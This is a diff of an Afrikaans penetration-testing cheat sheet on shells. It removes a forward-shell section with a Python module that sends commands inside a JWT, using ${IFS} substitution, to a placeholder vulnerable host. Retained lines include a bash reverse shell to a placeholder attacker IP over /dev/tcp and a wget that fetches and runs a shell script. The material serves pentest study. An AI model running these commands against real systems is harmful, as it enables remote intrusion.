@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>Aanwaartse dop
-
-Wanneer RCE beskikbaar is, maar ’n omgekeerde dop deur ’n brandmuur, NAT of uitgaande filtrering geblokkeer word, kan ’n aanwaartse dop oor die RCE-kanaal ’n semi-interaktiewe sessie bied.<sup>[[12]](#references)</sup>
-
-’n Aanbevole hulpmiddel hiervoor is [toboggan](https://github.com/n3rada/toboggan.git), wat ’n primitief vir opdraguitvoering in ’n interaktiewe sessie omskep.<sup>[[12]](#references)</sup>
-
-Om toboggan te gebruik, skep ’n Python-module wat by die RCE-konteks van jou teikenstelsel pas; sy module-koppelvlak vereis ’n funksie `execute(command, timeout)` wat die afvoer van die opdrag teruggee.<sup>[[12]](#references)</sup> Byvoorbeeld, ’n module genaamd `nix.py` kan soos volg gestruktureer word:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-Voer die module uit met toboggan se huidige opdragreëlformaat:<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-Dit begin die interaktiewe sessie. Gebruik vir die ingeboude Burp Suite-agterkant `toboggan --request burp_request.xml`; gebruik vir ’n opdrag-omhulsel-agterkant `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
-
-Nog ’n moontlikheid is die `IppSec`-implementering van ’n aanwaartse dop [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
-
-Jy moet die volgende dele wysig:<sup>[[13]](#references)</sup>
-
-- Die URL van die kwesbare gasheer
-- Die voor- en agtervoegsel van jou loonvrag (indien enige)
-- Die manier waarop die loonvrag gestuur word (opskrifte? data? bykomende inligting?)
-
-Dan kan jy **opdragte stuur** of die **`upgrade`-opdrag** gebruik om ’n volledige PTY te kry; die implementering peil die uitvoer met ’n benaderde interval van 1,3 sekondes.<sup>[[13]](#references)</sup>
+Wanneer ’n bestaande RCE-kanaal werk, maar ’n terugverbindingsdop deur ’n brandmuur, NAT of uitgaande filtering geblokkeer word, gebruik eerder [aanstuurdoppe oor die RCE-kanaal](../forward-shells-over-rce.md).
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Bash-verwysingshandleiding: Herleidings](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Bash-verwysingshandleiding: Bash aanroep](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Globale Socket-ontplooiingsinstruksies](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
